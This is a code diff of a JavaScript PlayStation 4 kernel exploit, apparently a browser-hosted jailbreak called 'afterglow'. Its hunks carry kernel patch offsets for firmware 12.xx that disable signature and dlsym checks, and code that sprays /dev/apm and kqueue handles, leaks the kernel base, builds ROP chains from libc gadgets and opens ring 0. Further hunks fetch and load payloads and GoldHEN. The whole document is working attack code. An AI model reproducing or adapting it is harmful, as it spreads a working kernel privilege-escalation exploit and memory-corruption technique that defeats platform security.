-    [0x02bd67d, "eb",        "copyin"],
-    [0x02bdb2d, "eb",        "copyinstr"],
-    [0x02bdbfd, "eb",        "copystr"],
-    [0x01b76a3, "eb04",      "dlsym, first check"],
-    [0x01b76b3, "eb04",      "dlsym, second check"],
-    [0x01b76d3, "90e9",      "dlsym, nop and jump"],
-    [0x01b7164, "90e9",      "load_prx"],
-    [0x01b7718, "90e93c01",  "dlsym, open it to every caller"],
-    [0x0627af4, "eb00",      "self verification"],
-    [0x06283df, "eb00",      "delayed panic on suspend"],
+  [0x0000acd, "eb",        "bcopy"],
+  [0x02bd3cd, "eb",        "bzero"],
+  [0x02bd411, "eb",        "pagezero"],
+  [0x02bd48d, "eb",        "memcpy"],
+  [0x02bd4d1, "eb",        "pagecopy"],
+  [0x02bd67d, "eb",        "copyin"],
+  [0x02bdb2d, "eb",        "copyinstr"],
+  [0x02bdbfd, "eb",        "copystr"],
+  [0x01b76a3, "eb04",      "dlsym, first check"],
+  [0x01b76b3, "eb04",      "dlsym, second check"],
+  [0x01b76d3, "90e9",      "dlsym, nop and jump"],
+  [0x01b7164, "90e9",      "load_prx"],
+  [0x01b7718, "90e93c01",  "dlsym, open it to every caller"],
+  [0x0627af4, "eb00",      "self verification"],
+  [0x06283df, "eb00",      "delayed panic on suspend"],
+  ],
+  "12.02": [
+  [0x0000acd, "eb",        "bcopy"],
+  [0x02bd3cd, "eb",        "bzero"],
+  [0x02bd411, "eb",        "pagezero"],
+  [0x02bd48d, "eb",        "memcpy"],
+  [0x02bd4d1, "eb",        "pagecopy"],
+  [0x02bd67d, "eb",        "copyin"],
+  [0x02bdb2d, "eb",        "copyinstr"],
+  [0x02bdbfd, "eb",        "copystr"],
+  [0x01b76a3, "eb04",      "dlsym, first check"],
+  [0x01b76b3, "eb04",      "dlsym, second check"],
+  [0x01b76d3, "90e9",      "dlsym, nop and jump"],
+  [0x01b7164, "90e9",      "load_prx"],
+  [0x01b7718, "90e93c01",  "dlsym, open it to every caller"],
+  [0x0627af4, "eb00",      "self verification"],
+  [0x06283df, "eb00",      "delayed panic on suspend"],
+  ],
+  "12.50": [
+  [0x0000acd, "eb",        "bcopy"],
+  [0x02bd40d, "eb",        "bzero"],
+  [0x02bd451, "eb",        "pagezero"],
+  [0x02bd4cd, "eb",        "memcpy"],
+  [0x02bd511, "eb",        "pagecopy"],
+  [0x02bd6bd, "eb",        "copyin"],
+  [0x02bdb6d, "eb",        "copyinstr"],
+  [0x02bdc3d, "eb",        "copystr"],
+  [0x01b76e3, "eb04",      "dlsym, first check"],
+  [0x01b76f3, "eb04",      "dlsym, second check"],
+  [0x01b7713, "90e9",      "dlsym, nop and jump"],
+  [0x01b71a4, "90e9",      "load_prx"],
+  [0x01b7758, "90e93c01",  "dlsym, open it to every caller"],
+  [0x0627b34, "eb00",      "self verification"],
+  [0x062841f, "eb00",      "delayed panic on suspend"],
+  ],
+  "12.52": [
+  [0x0000acd, "eb",        "bcopy"],
+  [0x02bd40d, "eb",        "bzero"],
+  [0x02bd451, "eb",        "pagezero"],
+  [0x02bd4cd, "eb",        "memcpy"],
+  [0x02bd511, "eb",        "pagecopy"],
+  [0x02bd6bd, "eb",        "copyin"],
+  [0x02bdb6d, "eb",        "copyinstr"],
+  [0x02bdc3d, "eb",        "copystr"],
+  [0x01b76e3, "eb04",      "dlsym, first check"],
+  [0x01b76f3, "eb04",      "dlsym, second check"],
+  [0x01b7713, "90e9",      "dlsym, nop and jump"],
+  [0x01b71a4, "90e9",      "load_prx"],
+  [0x01b7758, "90e93c01",  "dlsym, open it to every caller"],
+  [0x0627b34, "eb00",      "self verification"],
+  [0x062841f, "eb00",      "delayed panic on suspend"],
   ],
 };
 
 let PATCHES = null;
+
+/* ------------------------------------------------------------- the host */
 
 const STATE = { ctx: null, units: {}, clones: 0, base: null, stubs: {}, batch: undefined, retry: false };
 
@@ -463,113 +487,45 @@ function host() {
   return STATE.ctx;
 }
 
-function say(fmt) {
-  const ctx = STATE.ctx;
-  if (ctx && typeof ctx.mark === "function") ctx.mark("AG", fmt);
+function uiBanner(text, cls, tagText, pct) {
+  if (typeof document === "undefined") return;
+  const msg = document.getElementById("msg");
+  const st = document.getElementById("state");
+  const tag = document.getElementById("spgmStatusTag");
+  const bar = document.getElementById("spgmBar");
+
+  if (msg) {
+    msg.textContent = text;
+    msg.className = cls || "";
+  }
+  if (st) {
+    st.textContent = text;
+  }
+  if (tag && tagText) {
+    tag.textContent = tagText;
+  }
+  if (bar && typeof pct === "number") {
+    bar.style.width = Math.max(5, Math.min(100, pct)) + "%";
+  }
+  if (cls === "ok") {
+    document.body.classList.remove("fail");
+    document.body.classList.add("done");
+  } else if (cls === "bad") {
+    document.body.classList.remove("done");
+    document.body.classList.add("fail");
+  }
 }
 
-function showPlayPage(title, detail, fwLabel) {
-  if (typeof document === "undefined" || !document.body) return;
-  const existing = document.getElementById("spgm-play-page");
-  if (existing) existing.remove();
-
-  const wrap = document.createElement("div");
-  wrap.id = "spgm-play-page";
-  wrap.style.cssText = [
-    "position:fixed",
-    "inset:0",
-    "z-index:99999",
-    "background:linear-gradient(160deg,#090d16 0%,#121a2f 55%,#0b1020 100%)",
-    "color:#eef2ff",
-    "font-family:system-ui,-apple-system,Segoe UI,Roboto,sans-serif",
-    "display:flex",
-    "align-items:center",
-    "justify-content:center",
-    "padding:24px",
-  ].join(";");
-
-  const card = document.createElement("div");
-  card.style.cssText = [
-    "max-width:520px",
-    "width:100%",
-    "background:rgba(16,24,45,0.94)",
-    "border:1px solid rgba(120,150,255,0.28)",
-    "border-radius:16px",
-    "padding:28px",
-    "box-shadow:0 20px 60px rgba(0,0,0,0.65)",
-  ].join(";");
-
-  const badge = document.createElement("div");
-  badge.textContent = "SPGM PLAY • FW " + (fwLabel || FW_KEY || "14.04");
-  badge.style.cssText = [
-    "display:inline-block",
-    "font-size:12px",
-    "font-weight:700",
-    "letter-spacing:0.08em",
-    "padding:5px 10px",
-    "border-radius:999px",
-    "background:rgba(255,95,95,0.16)",
-    "color:#ff8a8a",
-    "border:1px solid rgba(255,95,95,0.35)",
-    "margin-bottom:14px",
-  ].join(";");
-
-  const h1 = document.createElement("h2");
-  h1.textContent = title || "SPGM Play • Firmware 14.04 incompatible";
-  h1.style.cssText = "margin:0 0 10px;font-size:22px;line-height:1.25;color:#ffffff;";
-
-  const p = document.createElement("p");
-  p.textContent = detail || "Firmware 14.04 incompatible on this host configuration.";
-  p.style.cssText = "margin:0 0 22px;font-size:14px;line-height:1.55;color:#c7d2fe;";
-
-  const actions = document.createElement("div");
-  actions.style.cssText = "display:flex;gap:12px;flex-wrap:wrap;";
-
-  const playBtn = document.createElement("button");
-  playBtn.type = "button";
-  playBtn.textContent = "Play";
-  playBtn.style.cssText = [
-    "cursor:pointer",
-    "border:none",
-    "border-radius:10px",
-    "padding:11px 18px",
-    "font-size:14px",
-    "font-weight:700",
-    "background:#3b82f6",
-    "color:#ffffff",
-  ].join(";");
-  playBtn.onclick = function () {
-    wrap.remove();
-    if (STATE.ctx) {
-      runAfterglow(STATE.ctx, { tries: 2 });
-    }
-  };
-
-  const closeBtn = document.createElement("button");
-  closeBtn.type = "button";
-  closeBtn.textContent = "Close";
-  closeBtn.style.cssText = [
-    "cursor:pointer",
-    "border:1px solid rgba(255,255,255,0.22)",
-    "border-radius:10px",
-    "padding:11px 18px",
-    "font-size:14px",
-    "font-weight:600",
-    "background:transparent",
-    "color:#e2e8f0",
-  ].join(";");
-  closeBtn.onclick = function () {
-    wrap.remove();
-  };
-
-  actions.appendChild(playBtn);
-  actions.appendChild(closeBtn);
-  card.appendChild(badge);
-  card.appendChild(h1);
-  card.appendChild(p);
-  card.appendChild(actions);
-  wrap.appendChild(card);
-  document.body.appendChild(wrap);
+function say(fmt) {
+  host().mark("AG", fmt);
+  if (typeof document === "undefined") return;
+  const out = document.getElementById("out");
+  if (out) {
+    const line = document.createElement("div");
+    line.textContent = fmt;
+    out.appendChild(line);
+    out.scrollTop = out.scrollHeight;
+  }
 }
 
 const LOW = 0x100000000;
@@ -628,30 +584,6 @@ function alloc(size) {
   return { ab: ab, u8: u8, dv: dv, at: c.bufAddr(ab) };
 }
 
-function clearKeepAlive() {
-  const c = STATE.ctx;
-  if (c && Array.isArray(c.keepAlive)) c.keepAlive.length = 0;
-}
-
-function notifyPs4(msg) {
-  try {
-    if (!stubFor(S.open) || !stubFor(S.write) || !stubFor(S.close)) return false;
-    const req = alloc(3120);
-    req.u8.fill(0);
-    req.dv.setInt32(0, 222, true);
-    const enc = new TextEncoder().encode(String(msg || ""));
-    const maxLen = Math.min(enc.length, 1023);
-    for (let i = 0; i < maxLen; i++) req.u8[48 + i] = enc[i];
-    const fd = sc(S.open, cstr("/dev/notification0").at, 1, 0).i32;
-    if (fd < 0) return false;
-    sc(S.write, fd, req.at, 3120);
-    sc(S.close, fd);
-    return true;
-  } catch (e) {
-    return false;
-  }
-}
-
 function rd4(at) { return host().p.read4(at) >>> 0; }
 function rd8(at) { const r = host().p.read8(at); return v(r.low, r.hi); }
 function wr1(at, b) { host().p.write1(at, b & 0xff); }
@@ -706,6 +638,8 @@ function cstr(s) {
 function splitNum(n) { return v(n % LOW, Math.floor(n / LOW)); }
 function asQ(x) { return (typeof x === "number") ? splitNum(x) : x; }
 
+/* ------------------------------------------------- machine code pad */
+
 function codeAt(pageAt, off) {
   return {
     at: plus(pageAt, off),
@@ -728,6 +662,8 @@ function codeAt(pageAt, off) {
     },
   };
 }
+
+/* ------------------------------------------------------- rop chain */
 
 function makeChain(buf, gad) {
   return {
@@ -776,6 +712,8 @@ function makeChain(buf, gad) {
   };
 }
 
+/* ----------------------------------------------------------- a shot */
+
 function shooter(gad) {
   const s = {
     g: gad, fired: 0, sprayed: 0, devs: [], queues: [],
@@ -790,25 +728,10 @@ function shooter(gad) {
     return fd;
   };
 
-  s.closeQueuedDevs = function () {
-    while (this.devs.length) {
-      const fd = this.devs.pop();
-      if (fd >= 0) {
-        try { sc(S.close, fd); } catch (e) {}
-      }
-    }
-    while (this.queues.length) {
-      const qfd = this.queues.pop();
-      if (qfd >= 0) {
-        try { sc(S.close, qfd); } catch (e) {}
-      }
-    }
-  };
-
   s.take = function (build, room) {
     this.why = null;
     if (this.hold("/dev/apm") < 0) {
-      this.why = "the clone node refused to open, errno " + host().errno();
+      this.why = "apm: clone refused, errno " + host().errno();
       return null;
     }
 
@@ -821,7 +744,7 @@ function shooter(gad) {
       if (refused.length < 4) refused.push(u + ":e" + host().errno());
     }
     if (unit < 0) {
-      this.why = "no apm unit among 0.." + TUNE.ceiling
+      this.why = "apm: no unit among 0.." + TUNE.ceiling
                  + " (" + Object.keys(STATE.units).length + " spent, refusals "
                  + refused.join(" ") + ")";
       return null;
@@ -831,23 +754,17 @@ function shooter(gad) {
 
     const doomed = sc(S.open, cstr("/dev/apm" + unit).at, 0).i32;
     if (doomed < 0) {
-      this.why = "second open of /dev/apm" + unit + " refused, errno " + host().errno();
+      this.why = "apm: second open of /dev/apm" + unit + " refused, errno " + host().errno();
       return null;
     }
 
     const q = sc(S.kqueue).i32;
-    if (q < 0) {
-      this.why = "kqueue failed, errno " + host().errno();
-      try { sc(S.close, doomed); } catch (e) {}
-      return null;
-    }
     this.queues.push(q);
-
     const ev = alloc(32);
     const arm = function () {
       ev.dv.setUint32(0, watched >>> 0, true);
       ev.dv.setUint32(4, 0, true);
-      ev.dv.setUint16(8, 0xffff, true);
+      ev.dv.setUint16(8, 0xFFFF, true);
       ev.dv.setUint16(10, 0x0001, true);
       ev.dv.setUint32(12, 0, true);
       ev.u8.fill(0, 16, 32);
@@ -855,9 +772,8 @@ function shooter(gad) {
     };
     const armed = arm();
     if (armed !== 0) {
-      this.why = "kevent would not arm on unit " + unit + ", rv=" + armed
+      this.why = "apm: kevent failed on unit " + unit + ", rv=" + armed
                  + " errno " + host().errno();
-      try { sc(S.close, doomed); } catch (e) {}
       return null;
     }
 
@@ -950,6 +866,8 @@ function qAt(buf, off) {
   return v(buf.dv.getUint32(off, true), buf.dv.getUint32(off + 4, true));
 }
 
+/* ----------------------------------------- ring 0 through syscall 11 */
+
 const GATE = 0x0a0, BODY = 0x0c0, OUT = 0x400, FLAG = 0x420, STAGE = 0x440;
 const STAGE_MAX = 0x400;
 const SIGIL = 0x600D600D;
@@ -1038,6 +956,8 @@ function openRing0(roomAt) {
 
   return r;
 }
+
+/* ------------------------------------------------------ the host's state */
 
 function isZero(q) { return !q || ((q.low >>> 0) === 0 && (q.hi >>> 0) === 0); }
 
@@ -1164,6 +1084,8 @@ function pinCore() {
     note: "every allowed core refused: " + versuche.join(" "),
   };
 }
+
+/* ------------------------------------------------------- the payload */
 
 async function fetchBytes(url, tag, ms) {
   let ctl = null, timer = null;
@@ -1293,6 +1215,8 @@ async function loadPayload(url, preloaded) {
       + (started ? " -- running" : " -- did NOT start"));
   return started;
 }
+
+/* ------------------------------------------------------- GoldHEN */
 
 const GH = {
   tor: 0x47c00, tram: 0x47c40, mark: 0x47e80, kptr: 0x47b20,
@@ -1498,9 +1422,10 @@ async function loadGoldhen(url, k, kbase, room, preloaded) {
     }
   }
   say("[g] " + good + " of " + GH_STEPS.length + " calls returned, " + silent + " silent");
-  if (silent === 0) notifyPs4("SPGM: GoldHEN loaded!");
   return silent === 0;
 }
+
+/* ------------------------------------------------- defusing the handles */
 
 let PADDING = 0;
 const OFF_STUB = 0x100, OFF_DEVS = 0x110, OFF_QUEUES = 0x170;
@@ -1625,7 +1550,6 @@ function teardown(k, kbase, ofs, devs, queues, room) {
     if (!f || !inHeap(f)) continue;
     const kq = k.read_v(f);
     if (!kq || !inHeap(kq)) continue;
-    k.write(plus(kq, 0xa4), new Uint8Array([0, 0, 0, 0]));
     const w = k.read_v(plus(kq, 0xa0));
     if (!w) continue;
     if ((w.hi >>> 0) !== 0) { if (k.write_v(plus(kq, 0xa0), v(w.low, 0))) notes++; }
@@ -1643,26 +1567,17 @@ function teardown(k, kbase, ofs, devs, queues, room) {
     }
   }
   if (left === 0 && moved > 0) { say("[t] all " + devs.length + " handles are on the copy"); return true; }
-  say("[t] " + left + " handles are still on the original -- keeping page active");
+  say("[t] " + left + " handles are still on the original -- the page must not go away");
   return false;
 }
 
+/* ------------------------------------------------------------ the probe */
+
 export function probeAfterglow(ctx) {
   STATE.ctx = ctx;
-  const fw = detectFirmware(ctx);
-  if (!setFirmware(fw)) {
-    say("no kernel stage for firmware " + (fw || "unknown") + " -- refusing");
-    if (fw === "14.04") {
-      showPlayPage(
-        "Firmware 14.04 incompatible",
-        "Firmware 14.04 has no verified kernel stage on this host.",
-        fw
-      );
-    }
-    return { ok: false, reasons: ["unsupported firmware " + (fw || "unknown")] };
-  }
-  if (fw === "14.04") {
-    say("[SPGM] 14.04 uses fallback offsets (14.02 anchor) -- verify on 14.04");
+  if (!setFirmware(ctx.fw)) {
+    ctx.mark("AG", "no kernel stage for firmware " + ctx.fw + " -- refusing");
+    return { ok: false, reasons: ["unsupported firmware " + ctx.fw] };
   }
   const out = { ok: false, reasons: [] };
   const no = function (why) { out.reasons.push(why); };
@@ -1706,7 +1621,7 @@ export function probeAfterglow(ctx) {
   let node = null;
   for (let i = 0; i < PROBE_NODES.length; i++) {
     const fd = sc(S.open, cstr(PROBE_NODES[i]).at, 0).i32;
-    if (fd >= 0) { node = PROBE_NODES[i]; sc(S.close, fd); break; }
+    if (fd >= 0) { node = PROBE_NODES[i]; break; }
   }
   out.probeNode = node;
   if (!node) no("no usable device node for the probe descriptor");
@@ -1717,10 +1632,7 @@ export function probeAfterglow(ctx) {
     if (fd < 0) break;
     held.push(fd);
   }
-  for (let i = 0; i < held.length; i++) {
-    try { sc(S.close, held[i]); } catch (e) {}
-  }
-  out.apm = held.length ? (held.length + " clones testable") : ("refused, errno " + host().errno());
+  out.apm = held.length ? (held.length + " clones held") : ("refused, errno " + host().errno());
   if (!held.length) no("/dev/apm cannot be opened in this sandbox");
 
   const open = [], refused = [];
@@ -1732,7 +1644,7 @@ export function probeAfterglow(ctx) {
   out.units = open.length;
   out.unitList = open.length ? open.join(",") : "none";
   out.unitRefused = refused.join(" ") || "-";
-  if (open.length < 3) no("only " + open.length + " apm units with " + held.length + " clones testable");
+  if (open.length < 3) no("only " + open.length + " apm units with " + held.length + " clones held");
 
   const pin = pinCore();
   out.pin = pin.ok ? ("core " + pin.core + " of [" + pin.allowed + "]") : ("FAILED: " + pin.note);
@@ -1797,37 +1709,29 @@ export function probeAfterglow(ctx) {
   say("probe UDP    " + out.udp + " of " + TUNE.sprays + " needed");
   say("probe SHOTS  " + out.units + " units, a run needs 3");
   if (out.ok) say("probe VERDICT usable");
-  else {
-    for (let i = 0; i < out.reasons.length; i++) say("probe BLOCKED " + out.reasons[i]);
-    if (fw === "14.04") {
-      showPlayPage(
-        "Firmware 14.04 incompatible",
-        "Probe blocked on firmware 14.04: " + out.reasons.join("; ") + ".",
-        fw
-      );
-    }
-  }
+  else for (let i = 0; i < out.reasons.length; i++) say("probe BLOCKED " + out.reasons[i]);
   return out;
 }
 
-async function attempt(ctx, opts) {
+/* --------------------------------------------------------------- the run */
+
+async function attempt(ctx, opts, num, max) {
   STATE.ctx = ctx;
   opts = opts || {};
   STATE.retry = false;
-  say("SPGM / afterglow -- ps4 kernel stage, firmware " + FW_KEY);
-  if (FW_KEY === "14.04") {
-    say("  warning: firmware 14.04 is unverified and may be incompatible");
-  }
+  const label = "Attempt " + num + "/" + max;
+  uiBanner("Afterglow — " + label + "...", "warn", "ATTEMPT " + num + "/" + max, Math.round((num / (max + 1)) * 100));
+  say("afterglow -- " + label + ", ps4 kernel exploit, firmware " + FW_KEY + " (raw13 host)");
 
   const missing = seedStubs();
   if (missing.length) {
-    say("  no libkernel stub for syscall " + missing.join(",") + " -- stopping here");
+    say("  no libkernel stub for syscall " + missing.join(",") + " -- stopping here (apm)");
     return false;
   }
 
   const pin = pinCore();
   if (!pin.ok) {
-    say("  cpu pin failed (" + pin.note + ") -- stopping here.");
+    say("  cpu pin failed (" + pin.note + ") -- apm");
     return false;
   }
   say("  pinned to core " + pin.core + " of [" + pin.allowed + "]");
@@ -1835,7 +1739,7 @@ async function attempt(ctx, opts) {
   {
     const m0 = sc(S.mmap, 0, 0x4000, 3, 0x1002, -1, 0);
     if (m0.i32 !== -1 && sc(S.mprotect, v(m0.lo, m0.hi), 0x4000, 7).i32 === 0) {
-      say("  kernel rwx already active on this session -- skipping duplicate shot");
+      say("  this kernel is already open -- a run has succeeded on this boot.");
       return false;
     }
   }
@@ -1843,14 +1747,14 @@ async function attempt(ctx, opts) {
   let lib = findLib("libSceLibcInternal.sprx");
   if (!lib.base) lib = findLibByShape();
   const libc = lib.base;
-  if (!libc) { say("  " + (lib.note || "libc is not mapped")); return false; }
+  if (!libc) { say("  " + (lib.note || "libc is not mapped") + " (apm)"); return false; }
 
   const gad = {};
   for (const name in GADGETS) {
     const want = unhex(GADGETS[name][1]);
     const at = plus(libc, GADGETS[name][0]);
     if (!sameBytes(rdbuf(at, want.length), want)) {
-      say("  gadget " + name + " is missing -- this is not the libc build we know");
+      say("  gadget " + name + " is missing (apm)");
       return false;
     }
     gad[name] = at;
@@ -1859,437 +1763,418 @@ async function attempt(ctx, opts) {
   const shot = shooter(gad);
   const hostPage = plus(libc, HOST.page), hostFree = plus(libc, HOST.free);
 
-  try {
-    let kbase = STATE.base;
-    if (kbase) {
-      say("[1] base " + text(kbase) + ", carried over from this session");
-    } else {
-      const win = alloc(TUNE.window + 16);
-      wipe(win, TUNE.window + 16);
+  /* ---- the kernel base ------------------------------------------------- */
 
-      const r = shot.take(function (c) {
-        c.gad("rcx"); c.num(14); c.gad("shr"); c.gad("shl");
-        c.grab(win.at, TUNE.window);
-      });
+  let kbase = STATE.base;
+  if (kbase) {
+    say("[1] base " + text(kbase) + ", carried over from this boot");
+  } else {
+    const win = alloc(TUNE.window + 16);
+    wipe(win, TUNE.window + 16);
 
-      const at = function (off) { return qAt(win, off); };
+    const r = shot.take(function (c) {
+      c.gad("rcx"); c.num(14); c.gad("shr"); c.gad("shl");
+      c.grab(win.at, TUNE.window);
+    });
 
-      let found = null;
-      for (let off = 0; off <= TUNE.window - 0x20; off += 8) {
+    const at = function (off) { return qAt(win, off); };
+
+    let found = null;
+    for (let off = 0; off <= TUNE.window - 0x20; off += 8) {
+      const a = at(off);
+      if (a.hi === 0xffffffff) {
+        const b = at(off + 8), c2 = at(off + 0x10), d = at(off + 0x18);
+        if (b.hi === 0xffffffff && c2.hi === 0xffffffff && d.hi === 0xffffffff
+            && ((b.low - a.low) >>> 0) === 0x20
+            && ((c2.low - a.low) >>> 0) === 0x40
+            && ((d.low - a.low) >>> 0) === 0x50) { found = a; break; }
+      }
+    }
+
+    let voted = null;
+    {
+      const mark = K.anchor % 0x4000, tally = {};
+      for (let off = 0; off <= TUNE.window - 8; off += 8) {
         const a = at(off);
-        if (a.hi === 0xffffffff) {
-          const b = at(off + 8), c2 = at(off + 0x10), d = at(off + 0x18);
-          if (b.hi === 0xffffffff && c2.hi === 0xffffffff && d.hi === 0xffffffff
-              && ((b.low - a.low) >>> 0) === 0x20
-              && ((c2.low - a.low) >>> 0) === 0x40
-              && ((d.low - a.low) >>> 0) === 0x50) { found = a; break; }
+        if (a.hi === 0xffffffff && a.low !== 0xffffffff && a.low % 0x4000 === mark) {
+          const b = (a.low - K.anchor) >>> 0;
+          if (b % 0x4000 === 0) tally[b] = (tally[b] || 0) + 1;
         }
       }
-
-      let voted = null;
-      {
-        const mark = K.anchor % 0x4000, tally = {};
-        for (let off = 0; off <= TUNE.window - 8; off += 8) {
-          const a = at(off);
-          if (a.hi === 0xffffffff && a.low !== 0xffffffff && a.low % 0x4000 === mark) {
-            const b = (a.low - K.anchor) >>> 0;
-            if (b % 0x4000 === 0) tally[b] = (tally[b] || 0) + 1;
-          }
-        }
-        let best = null, top = 0, second = 0;
-        for (const b in tally) {
-          const n = tally[b];
-          if (n > top) { second = top; best = Number(b); top = n; }
-          else if (n > second) second = n;
-        }
-        if (best !== null && top > second) voted = v(best + K.anchor, 0xffffffff);
+      let best = null, top = 0, second = 0;
+      for (const b in tally) {
+        const n = tally[b];
+        if (n > top) { second = top; best = Number(b); top = n; }
+        else if (n > second) second = n;
       }
-
-      if (found && voted && !same(found, voted)) {
-        say("[1] the two readings disagree: " + text(found) + " against " + text(voted)
-            + " -- stopping here");
-        return false;
-      }
-      found = found || voted;
-      if (found && ((found.low - K.anchor) >>> 0) % 0x4000 !== 0) {
-        say("[1] " + text(found) + " is not on the 16 KiB grid -- not a base, stopping here");
-        return false;
-      }
-
-      say("[1] leak: queue=" + r + " sprays=" + shot.sprayed + " anchor="
-          + (found ? text(found) : "missed")
-          + ((found && voted && same(found, voted)) ? " (both readings agree)" : ""));
-      if (!found) {
-        if (r === null && shot.sprayed === 0) {
-          say("    no free apm unit left in this pool -- stopping attempt.");
-          STATE.retry = false;
-        } else {
-          say("    the spray did not take");
-          STATE.retry = true;
-        }
-        return false;
-      }
-      kbase = plus(found, -K.anchor);
-      STATE.base = kbase;
-      say("    base " + text(kbase));
+      if (best !== null && top > second) voted = v(best + K.anchor, 0xffffffff);
     }
 
-    const kat = function (rva) { return plus(kbase, rva); };
-
-    let probe = -1, node = null;
-    for (let i = 0; i < PROBE_NODES.length && probe < 0; i++) {
-      probe = sc(S.open, cstr(PROBE_NODES[i]).at, 0).i32;
-      if (probe >= 0) node = PROBE_NODES[i];
+    if (found && voted && !same(found, voted)) {
+      say("[1] the two readings disagree: " + text(found) + " against " + text(voted) + " (apm)");
+      return false;
     }
-    if (probe < 0) { say("[2] no device node opened for the probe descriptor"); return false; }
-
-    for (let off = 0; off <= HOST.last - HOST.free - 4; off += 4) {
-      if (rd4(plus(hostFree, off)) !== 0) {
-        say("[2] the spare room behind libc is occupied -- nothing written");
-        sc(S.close, probe);
-        return false;
-      }
+    found = found || voted;
+    if (found && ((found.low - K.anchor) >>> 0) % 0x4000 !== 0) {
+      say("[1] " + text(found) + " is not on the 16 KiB grid (apm)");
+      return false;
     }
-    say("[2] probe fd " + probe + " on " + node + ", " + (HOST.last - HOST.free)
-        + " bytes of spare room behind libc");
 
-    let reach = TUNE.entries;
-    if (MAPS) {
-      for (let i = 0; i < MAPS.length; i++) {
-        const a0 = MAPS[i][0], b0 = MAPS[i][1];
-        const above = a0.hi < hostPage.hi || (a0.hi === hostPage.hi && a0.low <= hostPage.low);
-        const below = hostPage.hi < b0.hi || (hostPage.hi === b0.hi && hostPage.low < b0.low);
-        if (above && below) { reach = Math.min(TUNE.entries, i + 2); break; }
+    say("[1] leak: queue=" + r + " sprays=" + shot.sprayed + " anchor="
+        + (found ? text(found) : "missed")
+        + ((found && voted && same(found, voted)) ? " (both readings agree)" : ""));
+    if (!found) {
+      if (r === null && shot.sprayed === 0) {
+        say("    no free apm unit left (apm)");
+      } else {
+        say("    " + label + ": spray missed (apm)");
+        STATE.retry = true;
       }
+      return false;
     }
-    say("[3a] walking " + reach + " of " + TUNE.entries + " entries"
-        + (MAPS ? (", " + MAPS.length + " mapped") : ""));
+    kbase = plus(found, -K.anchor);
+    STATE.base = kbase;
+    say("    base " + text(kbase));
+  }
 
-    const note = alloc(128), ftab = alloc(0x100);
-    const maps = alloc(TUNE.entries * TUNE.stride + 0x100);
-    wipe(note, 128); wipe(ftab, 0x100); wipe(maps, TUNE.entries * TUNE.stride);
+  const kat = function (rva) { return plus(kbase, rva); };
 
-    const merged = ((ctx.params && ctx.params.get("shots")) || "4") === "3";
+  /* ---- handles and mappings, in one chain ------------------------------ */
 
-    const walkLoop = function (c) {
-      for (let k = 0; k < reach; k++) {
-        const src = c.grab(plus(maps.at, k * TUNE.stride), TUNE.stride);
-        c.load_rax(c.where(src));
-        c.gad("load8");
-      }
-    };
+  let probe = -1, node = null;
+  for (let i = 0; i < PROBE_NODES.length && probe < 0; i++) {
+    probe = sc(S.open, cstr(PROBE_NODES[i]).at, 0).i32;
+    if (probe >= 0) node = PROBE_NODES[i];
+  }
+  if (probe < 0) { say("[2] no device node opened for the probe descriptor (apm)"); return false; }
 
-    const r2 = shot.take(function (c) {
+  for (let off = 0; off <= HOST.last - HOST.free - 4; off += 4) {
+    if (rd4(plus(hostFree, off)) !== 0) {
+      say("[2] the spare room behind libc is occupied (apm)");
+      return false;
+    }
+  }
+  say("[2] probe fd " + probe + " on " + node + ", " + (HOST.last - HOST.free)
+      + " bytes of spare room behind libc");
+
+  let reach = TUNE.entries;
+  if (MAPS) {
+    for (let i = 0; i < MAPS.length; i++) {
+      const a0 = MAPS[i][0], b0 = MAPS[i][1];
+      const above = a0.hi < hostPage.hi || (a0.hi === hostPage.hi && a0.low <= hostPage.low);
+      const below = hostPage.hi < b0.hi || (hostPage.hi === b0.hi && hostPage.low < b0.low);
+      if (above && below) { reach = Math.min(TUNE.entries, i + 2); break; }
+    }
+  }
+  say("[3a] walking " + reach + " of " + TUNE.entries + " entries"
+      + (MAPS ? (", " + MAPS.length + " mapped") : ""));
+
+  const note = alloc(128), ftab = alloc(0x100);
+  const maps = alloc(TUNE.entries * TUNE.stride + 0x100);
+  wipe(note, 128); wipe(ftab, 0x100); wipe(maps, TUNE.entries * TUNE.stride);
+
+  const merged = ((ctx.params && ctx.params.get("shots")) || "4") === "3";
+
+  const walkLoop = function (c) {
+    for (let k = 0; k < reach; k++) {
+      const src = c.grab(plus(maps.at, k * TUNE.stride), TUNE.stride);
+      c.load_rax(c.where(src));
+      c.gad("load8");
+    }
+  };
+
+  const r2 = shot.take(function (c) {
+    c.slot(kat(K.swap_rbp));
+    c.save_rax(note.at);
+    c.slot(kat(K.swap_rbp));
+    c.load_rax(note.at);
+    c.follow(0);
+    c.follow(-0x148);
+    c.save_rax(plus(note.at, 8));
+    c.gad("load8");
+    c.save_rax(plus(note.at, 16));
+    c.follow(0x48);
+    c.follow(0);
+    c.follow(probe * 8);
+    c.save_rax(plus(note.at, 40));
+    c.gad("load8");
+    c.save_rax(plus(note.at, 48));
+    c.grab(ftab.at, 0x58);
+
+    if (merged) {
+      c.load_rax(plus(note.at, 16));
+      c.follow(0x168);
+      c.gad("load8");
+      walkLoop(c);
+    }
+  }, merged ? 0x1000 + reach * 0x100 : 0x1000);
+
+  const file = qAt(note, 40), ops = qAt(note, 48);
+  say("[3] chain=" + (r2 === null ? ("null -- " + shot.why) : r2) + " file=" + text(file) + " ops=" + text(ops));
+  if (!inHeap(file) || !inText(ops)) {
+    say("    " + label + ": handles implausible (apm)"); STATE.retry = true; return false;
+  }
+
+  let sane = 0;
+  for (let k = 0; k < 10; k++) if (inText(qAt(ftab, k * 8))) sane++;
+  if (sane < 6) { say("    operation table unusable, " + sane + " of 10 (apm)"); return false; }
+
+  let r2b = -1;
+  if (!merged) {
+    r2b = shot.take(function (c) {
       c.slot(kat(K.swap_rbp));
       c.save_rax(note.at);
       c.slot(kat(K.swap_rbp));
       c.load_rax(note.at);
       c.follow(0);
       c.follow(-0x148);
-      c.save_rax(plus(note.at, 8));
       c.gad("load8");
-      c.save_rax(plus(note.at, 16));
-      c.follow(0x48);
-      c.follow(0);
-      c.follow(probe * 8);
-      c.save_rax(plus(note.at, 40));
+      c.follow(0x168);
       c.gad("load8");
-      c.save_rax(plus(note.at, 48));
-      c.grab(ftab.at, 0x58);
-
-      if (merged) {
-        c.load_rax(plus(note.at, 16));
-        c.follow(0x168);
-        c.gad("load8");
-        walkLoop(c);
-      }
-    }, merged ? 0x1000 + reach * 0x100 : 0x1000);
-
-    const file = qAt(note, 40), ops = qAt(note, 48);
-    say("[3] chain=" + (r2 === null ? ("null -- " + shot.why) : r2) + " file=" + text(file) + " ops=" + text(ops));
